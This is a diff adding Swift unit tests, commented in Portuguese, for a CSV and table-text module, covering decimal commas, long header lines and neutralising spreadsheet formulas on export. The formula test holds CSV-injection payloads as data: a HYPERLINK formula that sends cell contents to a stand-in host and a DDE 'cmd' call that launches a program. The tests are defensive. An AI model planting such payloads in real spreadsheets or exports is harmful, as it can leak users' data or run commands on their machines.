@@ -57,6 +57,47 @@ struct TableTextTests {
         }
     }
 
+    @Test("Uma coluna só com vírgula decimal volta igual, com e sem nome, e o arquivo de outro programa também")
+    func singleDecimalColumn() throws {
+        for name in ["Valor", ""] {
+            let table = TableSnapshot(
+                columns: [.init(name: name, kind: .number, format: .init(decimals: 1))],
+                rows: [[.number(1.5)], [.number(2.5)], [.number(3)]])
+            let back = try TableText.table(fromCSV: Data(table.csv(locale: brazil).utf8), locale: brazil).table
+            #expect(back.columns.map(\.name) == [name] && back.rows == table.rows, "\(name)")
+        }
+        let bare = Data("Valor\n1,5\n2,5\n".utf8)
+        #expect(try TableText.table(fromCSV: bare, locale: brazil).table.rows == [[.number(1.5)], [.number(2.5)]])
+        // Num Mac de ponto decimal, a vírgula continua a separar.
+        #expect(try TableText.table(fromCSV: bare, locale: unitedStates).table.columns.count == 2)
+        #expect(try TableText.table(fromCSV: Data("A,B\n1,5\n2,5\n".utf8), locale: brazil).table.columns.count == 2)
+    }
+
+    @Test("Texto que a planilha executaria sai inerte no CSV e na cópia, volta igual, e o que não é fórmula não muda")
+    func formulasAreInert() throws {
+        let link = "=HYPERLINK(\"https://a.test?x=\"&A1,\"ver\")"
+        let texts = [link, "=1+1", "@SUM(A1:A2)", "+cmd|' /C calc'!A0", "-5 °C", "+55 (11) 99999-0000", "@fulana", "'aspas'", "-"]
+        let table = TableSnapshot(
+            columns: [.init(name: "=NOW()"), .init(name: "N", kind: .number)], rows: texts.map { [.text($0), .number(-5)] })
+        let csv = table.csv(locale: brazil)
+        #expect(csv.hasPrefix("'=NOW();N\r\n") && csv.contains("'=1+1;-5\r\n") && csv.contains("'@SUM(A1:A2);") && csv.contains("'+cmd|"))
+        #expect(csv.contains("\r\n-5 °C;-5\r\n") && csv.contains("\r\n+55 (11) 99999-0000;") && csv.contains("\r\n@fulana;"))
+        let back = try TableText.table(fromCSV: Data(csv.utf8), locale: brazil).table
+        #expect(back.columns.map(\.name) == ["=NOW()", "N"] && back.rows == table.rows)
+        #expect(try #require(TableText.pasted(table.tabSeparated(locale: brazil), locale: brazil)).table.rows == table.rows)
+    }
+
+    @Test("Texto comprido na primeira linha não vira título, nada se perde e a tabela cabe no mural")
+    func longFirstLine() throws {
+        let paragraph = String(repeating: "a", count: 1_001)
+        let read = try TableText.table(fromCSV: Data("\(paragraph);\nMês;Valor\nJan;1\n".utf8), locale: brazil)
+        #expect(read.title == nil && read.table.isValid)
+        #expect(read.table.columns.first?.name == paragraph || read.table.rows.first?.first == .text(paragraph))
+        let huge = String(repeating: "b", count: TableSnapshot.maximumTextCharacters + 1)
+        let header = try TableText.table(fromCSV: Data("\(huge);Valor\nJan;1\n".utf8), locale: brazil).table
+        #expect(header.isValid && header.rows.count == 2)
+    }
+
     @Test("Em Markdown a tabela fica alinhada, com as barras escapadas e os números à direita; o que não cabe inteiro segue texto")
     func markdown() throws {
         let text = try #require(TableText.markdown(ofPasted: "Mês\tValor\nJaneiro\t1.234,56\na|b\t2,5", locale: brazil))
